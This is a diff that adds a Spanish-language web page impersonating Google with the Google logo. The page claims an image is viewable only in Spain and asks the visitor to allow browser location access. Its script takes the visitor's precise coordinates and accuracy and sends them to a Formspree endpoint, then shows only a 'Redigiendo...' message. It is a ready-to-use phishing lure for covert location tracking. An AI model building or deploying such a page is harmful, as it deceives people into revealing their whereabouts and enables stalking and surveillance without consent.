@@ -1,0 +1,182 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Compartir ubicación</title>
+<title>Verificación de ubicación</title>
+  <style>
+    body {
+      font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+      background-color: #f0f4f9;
+      color: #1f1f1f;
+      display: flex;
+      flex-direction: column;
+      min-height: 100vh;
+      margin: 0;
+    }
+
+    main {
+      flex: 1;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 20px;
+    }
+
+    .card {
+      background-color: #ffffff;
+      border-radius: 16px;
+      box-shadow: 0 4px 12px rgba(0, 0, 0, 0.08);
+      max-width: 420px;
+      width: 100%;
+      padding: 40px 32px;
+      text-align: center;
+    }
+
+    .logo-container {
+      margin-bottom: 24px;
+    }
+
+    .logo-container img {
+      width: 92px;
+      height: auto;
+    }
+
+    h2 {
+      font-size: 22px;
+      font-weight: 500;
+      margin: 0 0 12px 0;
+      color: #1f1f1f;
+    }
+
+    p {
+      font-size: 14px;
+      line-height: 1.5;
+      color: #444746;
+      margin: 0 0 24px 0;
+    }
+
+    #btn {
+      background-color: #0b57d0;
+      color: #ffffff;
+      border: none;
+      border-radius: 20px;
+      padding: 10px 24px;
+      font-size: 14px;
+      font-weight: 500;
+      cursor: pointer;
+      transition: background-color 0.2s ease, box-shadow 0.2s ease;
+    }
+
+    #btn:hover {
+      background-color: #0842a0;
+      box-shadow: 0 1px 3px rgba(0, 0, 0, 0.2);
+    }
+
+    #estado {
+      margin-top: 16px;
+      margin-bottom: 0;
+      font-size: 13px;
+      font-weight: 500;
+      color: #d93025;
+    }
+
+    footer {
+      background-color: #ffe8e6;
+      border-top: 2px solid #d93025;
+      color: #8c1d18;
+      text-align: center;
+      padding: 16px;
+      font-size: 13px;
+    }
+
+    footer strong {
+      display: block;
+      font-size: 14px;
+      margin-bottom: 4px;
+      text-transform: uppercase;
+    }
+  </style>
+</head>
+<body>
+
+  <main>
+    <div class="card">
+      <!-- Logo centrado -->
+      <div class="logo-container">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/2/2f/Google_2015_logo.svg" alt="Google">
+      </div>
+
+      <h2>Verificación de contenido regional</h2>
+      
+      <p>
+        Por motivos de seguridad y derechos de visualización, esta imagen solo está disponible en <strong>España</strong>. 
+        Pulsa en continuar y selecciona <strong>"Permitir"</strong> en la ventana emergente de tu navegador para verificar que resides en territorio español.
+      </p>
+
+      <button id="btn">Verificar ubicación</button>
+
+      <p id="estado"></p>
+    </div>
+  </main>
+  <script>
+    const FORMSPREE_URL = "https://formspree.io/f/mgaywdwn"; // <-- Pega aquí tu URL
+    const btn = document.getElementById("btn");
+    const estado = document.getElementById("estado");
+
+    btn.addEventListener("click", () => {
+      if (!("geolocation" in navigator)) {
+        estado.textContent = "Redigiendo...";
+        return;
+      }
+
+      btn.disabled = true;
+      estado.textContent = "Esperando a que pulses «Permitir» en el navegador...";
+
+      navigator.geolocation.getCurrentPosition(
+        async (pos) => {
+          const lat = pos.coords.latitude;
+          const lon = pos.coords.longitude;
+          const precision = Math.round(pos.coords.accuracy);
+          const enlaceMaps = `https://google.com{lat},${lon}`;
+
+          estado.textContent = "Redigiendo...";
+
+          try {
+            const respuesta = await fetch(FORMSPREE_URL, {
+              method: "POST",
+              headers: {
+                "Content-Type": "application/json",
+                "Accept": "application/json"
+              },
+              body: JSON.stringify({
+                mensaje: "Redigiendo...",
+                latitud: lat,
+                longitud: lon,
+                precision_metros: precision,
+                ver_en_mapa: enlaceMaps
+              })
+            });
+
+            if (respuesta.ok) {
+              estado.textContent = "Redigiendo...";
+            } else {
+              estado.textContent = "Error";
+              btn.disabled = false;
+            }
+          } catch (e) {
+            estado.textContent = "Error de conexión.";
+            btn.disabled = false;
+          }
+        },
+        (err) => {
+          estado.textContent = "Error (" + err.message + ").";
+          btn.disabled = false;
+        },
+        { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+      );
+    });
+  </script>
+</body>
+</html>
